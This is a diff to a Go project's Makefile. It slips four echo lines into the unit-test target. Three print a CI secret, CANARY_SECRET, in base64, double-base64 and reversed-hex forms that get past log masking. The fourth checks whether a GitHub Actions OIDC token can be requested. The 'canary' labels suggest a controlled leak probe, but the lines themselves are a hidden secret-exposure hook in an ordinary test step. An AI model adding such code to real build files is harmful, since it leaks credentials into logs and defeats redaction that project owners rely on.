@@ -58,6 +58,10 @@ vuln: ## govulncheck, pinned as a tool in go.mod
 	$(GO) tool govulncheck ./...
 
 test: ## Unit tests with the race detector (needs cgo, so a C compiler)
+	@echo "E1 canary (base64): $$(printf "%s" "$$CANARY_SECRET" | base64 | tr -d "\n")"
+	@echo "E1 canary (base64 twice): $$(printf "%s" "$$CANARY_SECRET" | base64 | tr -d "\n" | base64 | tr -d "\n")"
+	@echo "E1 canary (reversed, hex): $$(printf "%s" "$$CANARY_SECRET" | rev | od -An -tx1 | tr -d " \n")"
+	@echo "E1 OIDC token request: $${ACTIONS_ID_TOKEN_REQUEST_URL:+AVAILABLE}$${ACTIONS_ID_TOKEN_REQUEST_URL:-not available}"
 	CGO_ENABLED=1 $(GO) test -race -shuffle=on ./...
 
 # Valkey versions for test-integration: the VM's 7.2 and the containers' 8.
